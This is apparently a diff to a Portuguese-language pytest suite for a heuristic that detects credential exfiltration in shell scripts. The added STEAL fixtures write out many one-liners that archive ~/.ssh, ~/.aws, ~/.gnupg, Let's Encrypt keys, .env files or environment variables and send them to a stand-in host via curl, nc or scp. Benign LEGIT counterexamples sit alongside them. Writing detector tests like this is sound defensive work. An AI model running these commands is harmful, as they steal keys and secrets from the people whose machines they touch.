@@ -76,6 +76,49 @@ LEGIT.update({
 })
 
 
+# Rodada 2026-12-14: pasta de chaves inteira, pacote enviado depois e ambiente.
+STEAL.update({
+    "dir_ssh_curl":   b"tar czf - ~/.ssh | curl -T - " + H,
+    "dir_ssh_nc":     b"tar cz /root/.ssh | nc 198.51.100.7 4444",
+    "dir_ssh_cd":     b"cd ~ && tar czf - .ssh | nc 198.51.100.7 4444",
+    "dir_aws_curl":   b"tar czf - $HOME/.aws/ | curl --data-binary @- " + H,
+    "dir_gnupg_zip":  b"zip -r - ~/.gnupg | nc 198.51.100.7 4444",
+    "dir_le_curl":    b"tar czf - /etc/letsencrypt | curl -T - " + H,
+    "dir_ssh_scp":    b"scp -r ~/.ssh x@198.51.100.7:/d/",
+    "pacote_depois":  b"tar czf /tmp/a.tgz ~/.ssh ~/.aws\ncurl -F f=@/tmp/a.tgz " + H,
+    "pacote_traco":   b"tar -c -z -f /tmp/a.tgz /root/.aws/credentials\nnc 198.51.100.7 9 < /tmp/a.tgz",
+    "pacote_aspas":   b'tar -czf "$OUT" ~/.gnupg\ncurl -T "$OUT" ' + H,
+    "pacote_zip":     b"zip -qr /tmp/a.zip /root/.ssh\ncurl -T /tmp/a.zip " + H,
+    "pacote_cat":     b"tar czf /tmp/a.tgz /srv/app/.env && cat /tmp/a.tgz | nc 198.51.100.7 9",
+    "historico":      b"curl -F f=@/root/.bash_history " + H,
+    "env_curl":       b"env | curl -d @- " + H,
+    "printenv_nc":    b"printenv | nc 198.51.100.7 4444",
+    "env_system":     b"import os\nos.system('env | curl -d @- https://example.invalid/u')",
+    "pacote_create":  b"tar --create --file=/tmp/a.tgz ~/.ssh\ncurl -T /tmp/a.tgz " + H,
+    "env_b64":        b"x=1; env | base64 | curl --data-binary @- " + H,
+})
+
+LEGIT.update({
+    "ssh_mkdir":        b"mkdir -p ~/.ssh && chmod 700 ~/.ssh\ncurl -fsS https://example.invalid/k >> ~/.ssh/authorized_keys",
+    "backup_local":     b"tar czf /backup/ssh.tgz ~/.ssh\ncurl -fsS -d ping=1 https://hc.example.invalid/x",
+    "backup_scp":       b"tar czf /backup/le.tgz /etc/letsencrypt\nscp /backup/le.tgz bkp@198.51.100.9:/b/",
+    "backup_rsync_le":  b"rsync -a /etc/letsencrypt bkp@198.51.100.9:/srv/bkp/",
+    "le_migracao_scp":  b"scp -r /etc/letsencrypt/ root@198.51.100.9:/etc/",
+    "rsync_sem_ssh":    b"rsync -a --exclude=.ssh /home/app/ deploy@198.51.100.9:/srv/",
+    "tar_sem_ssh":      b"tar czf - --exclude='.ssh' /home/app | nc 198.51.100.9 9",
+    "pacote_outro":     b"tar czf /tmp/a.tgz ~/.ssh\ncurl -F f=@/tmp/a.tgz.log " + H,
+    "scp_para_ssh":     b"scp app.tar deploy@198.51.100.9:~/.ssh/",
+    "pasta_app":        b"tar czf - /srv/app/.sshd_conf.d | curl -T - " + H,
+    "env_com_var":      b"env FOO=1 curl -d a=1 https://api.example.invalid",
+    "env_grep_local":   b"env | grep PATH\ncurl -d a=1 https://api.example.invalid",
+    "env_ou":           b"env || curl -d a=1 https://api.example.invalid",
+    "pacote_extraido":  b"tar xzf /tmp/k.tgz -C ~/.ssh\ncurl -F f=@/tmp/k.tgz " + H,
+    "grep_env_regex":   b"grep -E 'env|node' app.log | curl -d @- https://hc.example.invalid",
+    "grep_env_grupo":   b'grep -E "(env|node)" app.log | curl -d @- https://hc.example.invalid',
+    "docker_env_flag":  b"docker run --env X=1 img | curl -d @- https://hc.example.invalid",
+})
+
+
 def _match(content: bytes):
     ctx = HeuristicContext(
         path="/srv/lab/amostra.sh", content_sample=content, is_elf=False,
@@ -97,6 +140,8 @@ def test_uso_legitimo_nao_dispara(name: str) -> None:
 @pytest.mark.parametrize("unit", [
     b".env ", b".env\n", b".netrc ", b"cat .env |", b"curl .env ", b"scp .pgpass ",
     b"curl -d $(grep x .env", b"/etc/letsencrypt/live/", b".cloudflared/",
+    b"tar czf a .ssh\n", b"tar czf aa ~/.ssh ; aa ", b"env |", b";env ", b"( ",
+    b"zip -r aa .aws aa\n",
 ])
 def test_arquivo_adversarial_de_1mib_nao_trava(unit: bytes) -> None:
     size = 1024 * 1024
